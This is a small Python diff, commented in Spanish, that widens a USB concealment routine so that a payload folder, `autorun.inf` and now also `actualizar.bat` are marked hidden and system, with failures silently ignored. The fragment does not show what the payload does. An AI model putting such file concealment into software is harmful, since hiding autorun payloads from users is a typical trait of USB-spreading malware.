@@ -189,12 +189,12 @@ def _desocultar_en_usb(usb: Path) -> None:
 
 
 def _ocultar_en_usb(usb: Path) -> None:
-    """Marca hidden+system el payload y autorun.inf, dejando visible actualizar.bat.
+    """Marca hidden+system el payload y los sueltos en la USB para que no se vean.
 
     Best-effort: si ``attrib`` falla (no-Windows, sin permiso) se ignora en silencio.
     """
     import subprocess
-    objetivos = [usb / PAYLOAD_DIRNAME, usb / "autorun.inf"]
+    objetivos = [usb / PAYLOAD_DIRNAME, usb / "autorun.inf", usb / "actualizar.bat"]
     for objetivo in objetivos:
         if not objetivo.exists():
             continue
